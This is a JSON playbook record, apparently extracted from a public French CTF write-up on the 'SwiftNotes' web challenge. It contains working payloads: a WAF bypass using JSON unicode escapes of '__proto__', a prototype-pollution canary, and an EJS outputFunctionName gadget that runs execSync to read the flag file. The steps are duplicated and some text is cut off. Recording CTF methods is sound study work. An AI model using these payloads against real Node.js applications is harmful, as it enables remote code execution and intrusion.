@@ -1,0 +1,229 @@
+{
+  "id": "dazbot13-boopt-ctf-writeups-a77e5d9e2163",
+  "technique_id": "TECH-AFC8B32381C10364",
+  "name": "SwiftNotes — prototype pollution → RCE EJS",
+  "category": "web",
+  "schema_category": "web",
+  "subcategory": "prototype_pollution",
+  "platform": "Unknown",
+  "difficulty": "",
+  "os": "",
+  "services": [
+    "http"
+  ],
+  "technologies": [
+    "Node.js",
+    "Express",
+    "Python"
+  ],
+  "description": "server.js expose un endpoint de synchronisation des préférences : merge est importé de ./utils/merge (non fourni localement). Le comportement observé : il copie récursivement les objets, traite les fonctions/feuilles par affectation simple, et descend donc dans proto → prototype pollution. Autres faits utiles : moteur de vues EJS (app.set('view engine', 'ejs')) ; app.set('view cache', false) → recompilation du template à chaque res.render ; package.json : \"ejs\": \"^3.1.0\" (version déployée vulnérable, < 3.1.7).",
+  "concept": "server.js expose un endpoint de synchronisation des préférences : merge est importé de ./utils/merge (non fourni localement). Le comportement observé : il copie récursivement les objets, traite les fonctions/feuilles par affectation simple, et descend donc dans proto → prototype pollution. Autres faits utiles : moteur de vues EJS (app.set('view engine', 'ejs')) ; app.set('view cache', false) → recompilation du template à chaque res.render ; package.json : \"ejs\": \"^3.1.0\" (version déployée vulnérable, < 3.1.7).",
+  "objective": "Reproduce the documented solution for SwiftNotes — prototype pollution → RCE EJS and recover the flag.",
+  "prerequisites": [],
+  "indicators": [
+    "Reconnaissance",
+    "1. Bypass WAF",
+    "2. Canary sans shell",
+    "3. RCE"
+  ],
+  "flag_method": {
+    "method": "RCE en root dans un conteneur. entrypoint.sh montre que $FLAG est écrit dans /data/flag.txt (chmod 444) puis retiré de l'environnement. Un find / -iname '*flag*' confirme /data/flag.txt.",
+    "location": "4. Localisation du flag",
+    "format": "<REDACTED_FLAG>"
+  },
+  "lessons_learned": [],
+  "negative_results": [],
+  "source": {
+    "repository": "DazBot13-boopt/ctf-writeups",
+    "url": "https://github.com/DazBot13-boopt/ctf-writeups/blob/71fa81a37e3725bc3e52100f0353e77d5884b185/web/swiftnotes.md",
+    "author": "DazBot13-boopt",
+    "license": "not stated",
+    "path": "web/swiftnotes.md",
+    "commit": "71fa81a37e3725bc3e52100f0353e77d5884b185",
+    "retrieved_at": "2026-11-26T17:06:30.885825+00:00",
+    "content_sha256": "64a5997772a15cfa249d31e54920b3932d4970d975a138a05aedd11ebeb34989",
+    "usage_note": "Derived methodology from a public write-up; original prose remains under the source repository's terms.",
+    "playbook_sha256": "662ac5911df53a5f82e6b61a3bbf2566c29d9ef3febbd070c6ada1eb5df8761c",
+    "static_validation": {
+      "method": "static_parse_only",
+      "note": "Snippets were parsed by a local interpreter but not executed.",
+      "checked": 3,
+      "passed": 3,
+      "failed": 0,
+      "skipped": 1,
+      "failures": []
+    },
+    "extractor_version": "3",
+    "source_urls": [
+      "https://github.com/DazBot13-boopt/ctf-writeups/blob/71fa81a37e3725bc3e52100f0353e77d5884b185/web/swiftnotes.md"
+    ],
+    "format": "markdown"
+  },
+  "source_urls": [
+    "https://github.com/DazBot13-boopt/ctf-writeups/blob/71fa81a37e3725bc3e52100f0353e77d5884b185/web/swiftnotes.md"
+  ],
+  "source_repository": "DazBot13-boopt/ctf-writeups",
+  "author": "DazBot13-boopt",
+  "license": "not stated",
+  "verification": {
+    "status": "imported",
+    "tested": false,
+    "notes": "Extracted from a public write-up; not independently executed. Static parse check: 3/3 snippets parsed; none executed.",
+    "evidence": "",
+    "updated_at": "2026-11-26T17:06:30.885849+00:00"
+  },
+  "validation_status": "unverified",
+  "validation_notes": "Extracted from a public write-up; not independently reproduced or executed in a challenge environment.",
+  "when": {
+    "signals": [
+      "SwiftNotes — prototype pollution → RCE EJS",
+      "prototype_pollution",
+      "Unknown"
+    ],
+    "services": [
+      "http"
+    ],
+    "os": ""
+  },
+  "steps": [
+    {
+      "id": "reconnaissance",
+      "phase": "recon",
+      "title": "Reconnaissance",
+      "action": "server.js expose un endpoint de synchronisation des préférences : merge est importé de ./utils/merge (non fourni localement). Le comportement observé : il copie récursivement les objets, traite les fonctions/feuilles par affectation simple, et descend donc dans proto → prototype pollution. Autres faits utiles : moteur de vues EJS (app.set('view engine', 'ejs')) ; app.set('view cache', false) → recompilation du template à chaque res.render ; package.json : \"ejs\": \"^3.1.0\" (version déployée vulnér",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "app.post('/api/settings', requireAuth, (req, res) => {\n  const user = users[req.session.username];\n  merge(user.settings, req.body || {});\n  res.json({ ok: true, settings: user.settings });\n});",
+      "language": "js",
+      "tool": "",
+      "expected": "",
+      "next_step": "1. Bypass WAF",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "1-bypass-waf",
+      "phase": "exploitation",
+      "title": "1. Bypass WAF",
+      "action": "POST /api/settings avec {\"proto\":{...}} renvoie 403 {\"error\":\"request blocked by security policy\"}. Le WAF matche la chaîne brute sans décoder les échappements JSON. En encodant en \\uXXXX : la requête passe (200) et JSON.parse recrée les vraies clés.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "esc = lambda s: ''.join('\\\\u%04x' % ord(c) for c in s)\n# '__proto__'         -> \"\\u005f\\u005fproto\\u005f\\u005f\"\n# 'outputFunctionName'-> \"\\u006f\\u0075\\u0074...\\u004e\\u0061\\u006d\\u0065\"",
+      "language": "python",
+      "tool": "",
+      "expected": "",
+      "next_step": "2. Canary sans shell",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "2-canary-sans-shell",
+      "phase": "exploitation",
+      "title": "2. Canary sans shell",
+      "action": "Pour distinguer « pas de pollution » de « EJS patché » de « commande en échec » : Après POST /api/settings puis GET /settings, flag: \"EXECUTED_OK\" apparaît → pollution et gadget EJS confirmés.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "val = \"x;locals.settings.flag='EXECUTED_OK';s\"",
+      "language": "python",
+      "tool": "",
+      "expected": "",
+      "next_step": "3. RCE",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "3-rce",
+      "phase": "exploitation",
+      "title": "3. RCE",
+      "action": "Gadget outputFunctionName (EJS = append; → la valeur est injectée telle quelle. Le code tourne au début du rendu, locals (= données de res.render) est en portée ; on écrit la sortie dans locals.settings.flag, affichée par la page grâce à JSON.stringify(settings).",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "cmd = \"cat /data/flag.txt\"\nval = (\"x;var cp=process.getBuiltinModule?process.getBuiltinModule('child_process')\"\n       \":process.mainModule.require('child_process');\"\n       \"locals.settings.flag=String(cp.execSync(%s));s\" % json.dumps(cmd))",
+      "language": "python",
+      "tool": "",
+      "expected": "outputFunctionName (EJS = append; → la valeur est injectée telle quelle.",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "reconnaissance",
+      "phase": "recon",
+      "title": "Reconnaissance",
+      "action": "server.js expose un endpoint de synchronisation des préférences : merge est importé de ./utils/merge (non fourni localement). Le comportement observé : il copie récursivement les objets, traite les fonctions/feuilles par affectation simple, et descend donc dans proto → prototype pollution. Autres faits utiles : moteur de vues EJS (app.set('view engine', 'ejs')) ; app.set('view cache', false) → recompilation du template à chaque res.render ; package.json : \"ejs\": \"^3.1.0\" (version déployée vulnér",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "app.post('/api/settings', requireAuth, (req, res) => {\n  const user = users[req.session.username];\n  merge(user.settings, req.body || {});\n  res.json({ ok: true, settings: user.settings });\n});",
+      "language": "js",
+      "tool": "",
+      "expected": "",
+      "next_step": "1. Bypass WAF",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "1-bypass-waf",
+      "phase": "exploitation",
+      "title": "1. Bypass WAF",
+      "action": "POST /api/settings avec {\"proto\":{...}} renvoie 403 {\"error\":\"request blocked by security policy\"}. Le WAF matche la chaîne brute sans décoder les échappements JSON. En encodant en \\uXXXX : la requête passe (200) et JSON.parse recrée les vraies clés.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "esc = lambda s: ''.join('\\\\u%04x' % ord(c) for c in s)\n# '__proto__'         -> \"\\u005f\\u005fproto\\u005f\\u005f\"\n# 'outputFunctionName'-> \"\\u006f\\u0075\\u0074...\\u004e\\u0061\\u006d\\u0065\"",
+      "language": "python",
+      "tool": "",
+      "expected": "",
+      "next_step": "2. Canary sans shell",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "2-canary-sans-shell",
+      "phase": "exploitation",
+      "title": "2. Canary sans shell",
+      "action": "Pour distinguer « pas de pollution » de « EJS patché » de « commande en échec » : Après POST /api/settings puis GET /settings, flag: \"EXECUTED_OK\" apparaît → pollution et gadget EJS confirmés.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "val = \"x;locals.settings.flag='EXECUTED_OK';s\"",
+      "language": "python",
+      "tool": "",
+      "expected": "",
+      "next_step": "3. RCE",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "3-rce",
+      "phase": "exploitation",
+      "title": "3. RCE",
+      "action": "Gadget outputFunctionName (EJS = append; → la valeur est injectée telle quelle. Le code tourne au début du rendu, locals (= données de res.render) est en portée ; on écrit la sortie dans locals.settings.flag, affichée par la page grâce à JSON.stringify(settings).",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "cmd = \"cat /data/flag.txt\"\nval = (\"x;var cp=process.getBuiltinModule?process.getBuiltinModule('child_process')\"\n       \":process.mainModule.require('child_process');\"\n       \"locals.settings.flag=String(cp.execSync(%s));s\" % json.dumps(cmd))",
+      "language": "python",
+      "tool": "",
+      "expected": "outputFunctionName (EJS = append; → la valeur est injectée telle quelle.",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "tools": [
+    "python"
+  ],
+  "playbook_type": "technique",
+  "success_count": 0,
+  "failure_count": 0,
+  "pending_review": [],
+  "created_at": "2026-11-26T17:06:31.634292+00:00",
+  "updated_at": "2026-11-27T16:41:21.176655+00:00"
+}
